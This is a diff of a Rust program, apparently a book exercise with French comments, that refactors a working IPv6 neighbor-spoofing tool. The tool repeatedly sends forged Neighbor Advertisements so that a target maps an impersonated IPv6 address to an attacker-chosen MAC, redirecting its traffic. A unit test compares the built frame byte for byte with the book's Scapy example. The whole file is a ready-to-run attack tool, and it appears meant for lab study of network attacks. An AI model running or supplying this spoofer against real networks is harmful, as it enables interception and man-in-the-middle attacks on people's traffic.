@@ -1,12 +1,15 @@
-// Usurpation IPv6 des voisins (p. 133-134)
-// Envoie un Neighbor Advertisement IPv6 avec une fausse adresse MAC.
 // Nécessite root / CAP_NET_RAW.
 
 use pnet::datalink::{self, Channel::Ethernet, NetworkInterface};
 use pnet::packet::ethernet::{EtherTypes, MutableEthernetPacket};
+use pnet::packet::icmpv6::ndp::{MutableNeighborAdvertPacket, NdpOption, NdpOptionTypes, NeighborAdvertFlags};
+use pnet::packet::icmpv6::{self, Icmpv6Packet, Icmpv6Types};
+use pnet::packet::ip::IpNextHeaderProtocols;
+use pnet::packet::ipv6::MutableIpv6Packet;
 use pnet::util::MacAddr;
 use std::env;
 use std::net::Ipv6Addr;
+use std::str::FromStr;
 use std::thread;
 use std::time::Duration;
 
@@ -21,130 +24,53 @@ fn interface_par_nom(nom: &str) -> NetworkInterface {
         })
 }
 
-fn parse_mac(s: &str) -> MacAddr {
-    let octets: Vec<u8> = s
-        .split(':')
-        .map(|h| u8::from_str_radix(h, 16).expect("MAC invalide"))
-        .collect();
-    assert_eq!(octets.len(), 6, "MAC invalide");
-    MacAddr(octets[0], octets[1], octets[2], octets[3], octets[4], octets[5])
-}
-
-fn parse_ipv6(s: &str) -> Ipv6Addr {
-    s.parse().unwrap_or_else(|_| {
-        eprintln!("Adresse IPv6 invalide : {s}");
+fn lire<T: FromStr>(texte: &str, quoi: &str) -> T {
+    texte.parse().unwrap_or_else(|_| {
+        eprintln!("{quoi} invalide : {texte}");
         std::process::exit(1);
     })
 }
 
-/// Calcule la somme de contrôle ICMPv6 (RFC 2460, pseudo-en-tête IPv6).
-fn checksum_icmpv6(src: &Ipv6Addr, dst: &Ipv6Addr, icmpv6: &[u8]) -> u16 {
-    let mut sum: u32 = 0;
-    // Pseudo-header : src (16) + dst (16) + length (4) + next header (4)
-    for chunk in src.octets().chunks(2) {
-        sum += u16::from_be_bytes([chunk[0], chunk[1]]) as u32;
-    }
-    for chunk in dst.octets().chunks(2) {
-        sum += u16::from_be_bytes([chunk[0], chunk[1]]) as u32;
-    }
-    let len = icmpv6.len() as u32;
-    sum += (len >> 16) as u32;
-    sum += (len & 0xffff) as u32;
-    sum += 58u32; // ICMPv6 next header
-    // ICMPv6 body
-    let mut i = 0;
-    while i + 1 < icmpv6.len() {
-        sum += u16::from_be_bytes([icmpv6[i], icmpv6[i + 1]]) as u32;
-        i += 2;
-    }
-    if i < icmpv6.len() {
-        sum += (icmpv6[i] as u32) << 8;
-    }
-    while sum >> 16 != 0 {
-        sum = (sum & 0xffff) + (sum >> 16);
-    }
-    !(sum as u16)
-}
+/// Annonce de voisin : `usurpee` se trouverait à l'adresse `mac`. Comme dans le livre, `mac` est aussi
+/// la source de la trame : un commutateur dirige alors vers nous ce qui est envoyé à cette adresse.
+fn annonce(mac_cible: MacAddr, usurpee: Ipv6Addr, cible: Ipv6Addr, mac: MacAddr) -> [u8; 86] {
+    let mut trame = [0; 86];
+    let mut eth = MutableEthernetPacket::new(&mut trame).unwrap();
+    eth.set_destination(mac_cible);
+    eth.set_source(mac);
+    eth.set_ethertype(EtherTypes::Ipv6);
 
-fn construire_trame(
-    src_mac: MacAddr,
-    dst_mac: MacAddr,
-    src_ipv6: Ipv6Addr,
-    dst_ipv6: Ipv6Addr,
-    target: Ipv6Addr,
-    fake_mac: MacAddr,
-) -> Vec<u8> {
-    // ICMPv6 NA (24 octets) + NDOptDstLLAddr (8 octets) = 32 octets ICMPv6
-    let icmpv6_len = 24 + 8;
-    let ip6_payload_len = icmpv6_len;
-    let total = 14 + 40 + icmpv6_len; // Ethernet + IPv6 + ICMPv6
-    let mut buf = vec![0u8; total];
+    let mut ip = MutableIpv6Packet::new(&mut trame[14..]).unwrap();
+    ip.set_version(6);
+    ip.set_payload_length(32);
+    ip.set_next_header(IpNextHeaderProtocols::Icmpv6);
+    ip.set_hop_limit(255); // toute autre valeur fait ignorer l'annonce (RFC 4861)
+    ip.set_source(usurpee);
+    ip.set_destination(cible);
 
-    // Ethernet
-    {
-        let mut eth = MutableEthernetPacket::new(&mut buf[..14]).unwrap();
-        eth.set_destination(dst_mac);
-        eth.set_source(src_mac);
-        eth.set_ethertype(EtherTypes::Ipv6);
-    }
-
-    // IPv6
-    let ip6 = &mut buf[14..54];
-    ip6[0] = 0x60; // version 6
-    // payload length
-    ip6[4] = (ip6_payload_len >> 8) as u8;
-    ip6[5] = ip6_payload_len as u8;
-    ip6[6] = 58; // next header = ICMPv6
-    ip6[7] = 255; // hop limit (obligatoire pour NDP)
-    ip6[8..24].copy_from_slice(&src_ipv6.octets());
-    ip6[24..40].copy_from_slice(&dst_ipv6.octets());
-
-    // ICMPv6 Neighbor Advertisement
-    let na = &mut buf[54..54 + icmpv6_len];
-    na[0] = 136; // type = Neighbor Advertisement
-    na[1] = 0;   // code
-    // na[2..4] = checksum (rempli après)
-    // Flags: R=0, S=0, O=1 (Override)
-    na[4] = 0x20; // O flag
-    // Target address
-    na[8..24].copy_from_slice(&target.octets());
-    // Option: Destination Link-Layer Address
-    na[24] = 2;  // type
-    na[25] = 1;  // length (en unités de 8 octets)
-    na[26] = fake_mac.0;
-    na[27] = fake_mac.1;
-    na[28] = fake_mac.2;
-    na[29] = fake_mac.3;
-    na[30] = fake_mac.4;
-    na[31] = fake_mac.5;
-
-    // Checksum ICMPv6
-    let cksum = checksum_icmpv6(&src_ipv6, &dst_ipv6, na);
-    na[2] = (cksum >> 8) as u8;
-    na[3] = cksum as u8;
-
-    buf
+    let mut na = MutableNeighborAdvertPacket::new(&mut trame[54..]).unwrap();
+    na.set_icmpv6_type(Icmpv6Types::NeighborAdvert);
+    na.set_flags(NeighborAdvertFlags::Override);
+    na.set_target_addr(usurpee);
+    na.set_options(&[NdpOption { option_type: NdpOptionTypes::TargetLLAddr, length: 1, data: mac.octets().to_vec() }]);
+    let somme = icmpv6::checksum(&Icmpv6Packet::new(&trame[54..]).unwrap(), &usurpee, &cible);
+    trame[56..58].copy_from_slice(&somme.to_be_bytes());
+    trame
 }
 
 fn main() {
     let args: Vec<String> = env::args().collect();
     if args.len() < 6 {
-        eprintln!(
-            "Usage: {} <iface> <dst_mac> <src_ipv6> <dst_ipv6> <fake_mac> [intervalle_sec]",
-            args[0]
-        );
-        eprintln!("Exemple: {} br0 00:00:00:00:00:0b fe80::1 fe80::2 00:00:00:00:00:0c 5", args[0]);
+        eprintln!("Usage: exo05_ipv6_neighbor_spoof <interface> <mac_cible> <ipv6_usurpée> <ipv6_cible> <mac_annoncée> [intervalle_s]");
+        eprintln!("Exemple du livre : exo05_ipv6_neighbor_spoof br0 00:00:00:00:00:0b fe80::1 fe80::2 00:00:00:00:00:0c 5");
         std::process::exit(1);
     }
+    let mac_cible = lire(&args[2], "Adresse MAC de la cible");
+    let usurpee = lire(&args[3], "Adresse IPv6 usurpée");
+    let cible = lire(&args[4], "Adresse IPv6 de la cible");
+    let mac = lire(&args[5], "Adresse MAC annoncée");
+    let intervalle = args.get(6).map_or(5, |s| lire(s, "Intervalle"));
     let iface = interface_par_nom(&args[1]);
-    let dst_mac = parse_mac(&args[2]);
-    let src_ipv6 = parse_ipv6(&args[3]);
-    let dst_ipv6 = parse_ipv6(&args[4]);
-    let fake_mac = parse_mac(&args[5]);
-    let intervalle: u64 = args.get(6).and_then(|s| s.parse().ok()).unwrap_or(5);
-
-    let src_mac = iface.mac.unwrap_or(fake_mac);
-    let target = src_ipv6; // On annonce notre propre IPv6 usurpée
 
     let (mut tx, _rx) = match datalink::channel(&iface, Default::default()) {
         Ok(Ethernet(tx, rx)) => (tx, rx),
@@ -158,16 +84,28 @@ fn main() {
         }
     };
 
-    let trame = construire_trame(src_mac, dst_mac, src_ipv6, dst_ipv6, target, fake_mac);
-
-    eprintln!(
-        "Envoi NA toutes les {intervalle}s : {src_ipv6} → {dst_ipv6}, MAC {fake_mac} (Ctrl-C pour arrêter)"
-    );
+    eprintln!("Annonce à {cible}, toutes les {intervalle} s : {usurpee} est à {mac} (Ctrl-C pour arrêter)");
+    let trame = annonce(mac_cible, usurpee, cible, mac);
     loop {
         tx.send_to(&trame, None).unwrap().unwrap_or_else(|e| {
             eprintln!("Envoi : {e}");
             std::process::exit(1);
         });
         thread::sleep(Duration::from_secs(intervalle));
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn annonce_du_livre_identique_a_celle_de_scapy() {
+        // Ether/IPv6/ICMPv6ND_NA/ICMPv6NDOptDstLLAddr, avec les valeurs de la page 134.
+        let attendue = b"\0\0\0\0\0\x0b\0\0\0\0\0\x0c\x86\xdd\
+            \x60\0\0\0\0\x20\x3a\xff\xfe\x80\0\0\0\0\0\0\0\0\0\0\0\0\0\x01\xfe\x80\0\0\0\0\0\0\0\0\0\0\0\0\0\x02\
+            \x88\0\x5a\x11\x20\0\0\0\xfe\x80\0\0\0\0\0\0\0\0\0\0\0\0\0\x01\x02\x01\0\0\0\0\0\x0c";
+        let (b, c) = (MacAddr::new(0, 0, 0, 0, 0, 11), MacAddr::new(0, 0, 0, 0, 0, 12));
+        assert_eq!(annonce(b, "fe80::1".parse().unwrap(), "fe80::2".parse().unwrap(), c), *attendue);
     }
 }
